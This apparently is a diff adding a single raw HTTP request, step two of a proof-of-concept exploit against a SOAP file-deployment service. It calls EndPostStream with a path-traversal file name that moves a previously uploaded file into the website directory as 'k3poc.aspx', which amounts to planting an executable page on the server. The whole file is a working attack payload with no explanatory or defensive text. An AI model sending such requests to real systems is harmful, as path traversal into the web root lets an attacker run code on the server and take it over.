@@ -1,0 +1,9 @@
+POST /App/mservice HTTP/1.1
+Host: 127.0.0.1:8098
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://tempuri.org/IWebServerDeployer/EndPostStream"
+User-Agent: Mozilla/5.0
+Connection: close
+Content-Length: 310
+
+<?xml version="1.0" encoding="utf-8"?><s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/"><s:Body><EndPostStream xmlns="http://tempuri.org/"><orgFileName>REPLACE_WITH_GUID_FROM_STEP1</orgFileName><newName>..\..\..\WebSite\RptTimingFilePath\k3poc.aspx</newName></EndPostStream></s:Body></s:Envelope>
